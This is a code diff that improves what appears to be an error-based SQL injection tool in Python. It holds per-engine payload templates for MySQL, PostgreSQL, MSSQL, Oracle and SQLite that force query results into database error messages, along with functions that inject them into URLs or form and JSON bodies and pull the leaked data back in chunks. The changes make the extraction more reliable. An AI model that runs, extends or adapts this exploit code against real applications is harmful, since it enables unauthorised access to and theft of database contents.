@@ -18,7 +18,7 @@ Examples:
 * marks the injection point; for string context keep the quote (--prefix '), for
 numeric use a space (--prefix ' ') leaving the base value before the *.
 """
-import requests, re, sys, argparse, html
+import requests, re, sys, argparse, html, json
 from urllib.parse import quote
 try: requests.packages.urllib3.disable_warnings()
 except Exception: pass
@@ -26,13 +26,16 @@ except Exception: pass
 S, E = "SXS", "EXE"                       # start/end markers around the data
 RX = re.compile(S + r"(.*?)" + E, re.S)
 
-# per-engine reflecting expression ({d} = text subquery, already chunked with substr)
+# per-engine reflecting expression ({d} = text subquery, already chunked with substr).
+# The markers are assembled by the database, so a page that echoes the payload back
+# never contains them: only a real error message does.
+S1, S2, E1, E2 = S[:2], S[2:], E[:2], E[2:]
 REFLECT = {
-    "mysql":    "extractvalue(1,concat(0x7e,'" + S + "',({d}),'" + E + "'))",
-    "postgres": "1=CAST(('" + S + "'||({d})||'" + E + "') AS int)",
-    "mssql":    "1=CONVERT(int,'" + S + "'+({d})+'" + E + "')",
-    "oracle":   "1=(SELECT UPPER(XMLType(CHR(60)||CHR(58)||'" + S + "'||({d})||'" + E + "'||CHR(62))) FROM dual)",
-    "sqlite":   "json_extract('{}','" + S + "'||({d})||'" + E + "')",
+    "mysql":    "extractvalue(1,concat(0x7e,'" + S1 + "','" + S2 + "',({d}),'" + E1 + "','" + E2 + "'))",
+    "postgres": "1=CAST(('" + S1 + "'||'" + S2 + "'||({d})||'" + E1 + "'||'" + E2 + "') AS int)",
+    "mssql":    "1=CONVERT(int,'" + S1 + "'+'" + S2 + "'+({d})+'" + E1 + "'+'" + E2 + "')",
+    "oracle":   "1=(SELECT UPPER(XMLType(CHR(60)||CHR(58)||'" + S1 + "'||'" + S2 + "'||({d})||'" + E1 + "'||'" + E2 + "'||CHR(62))) FROM dual)",
+    "sqlite":   "json_extract('{}','" + S1 + "'||'" + S2 + "'||({d})||'" + E1 + "'||'" + E2 + "')",
 }
 SUBSTR = {"mssql": "substring(({e}),{o},{n})"}          # the rest use substr(...)
 CHUNK  = {"mysql": 20}                                  # mysql: extractvalue ~32 chars; others large
@@ -88,12 +91,18 @@ def headers_from(args):
     if args.cookie: h["Cookie"] = args.cookie
     return h
 
+def body_encode(data, payload):
+    """URL-encode for form bodies; JSON-escape when the body is JSON."""
+    if data.lstrip()[:1] in ("{", "["):
+        return json.dumps(payload)[1:-1]
+    return quote(payload, safe="")
+
 def send(args, payload):
     url, data, params = args.url, args.data, None
     if "*" in url:
         url = url.replace("*", quote(payload, safe=""))
     elif data and "*" in data:
-        data = data.replace("*", quote(payload, safe=""))
+        data = data.replace("*", body_encode(data, payload))
     elif data:
         data = re.sub(r'((^|&)' + re.escape(args.param) + r'=)[^&]*',
                       lambda m: m.group(1) + quote(payload, safe=""), data)
@@ -112,7 +121,7 @@ def chunk_expr(engine, text_sql, off, n):
 
 def leak_chunk(args, data_sql):
     reflect = REFLECT[args.engine].replace("{d}", data_sql)
-    payload = " ".join(x for x in [args.prefix, args.op, reflect, args.suffix] if x).strip()
+    payload = " ".join(x for x in [args.prefix, args.op, reflect, args.suffix] if x).rstrip()
     body = send(args, payload)
     m = RX.search(body)
     if not m:
@@ -128,7 +137,7 @@ def read(args, text_sql):
         if not part:
             break
         out += part
-        if len(part) < n:
+        if len(part) < n or len(out) > 200000:      # short chunk = end of data; the cap stops runaway loops
             break
         off += n
     return out
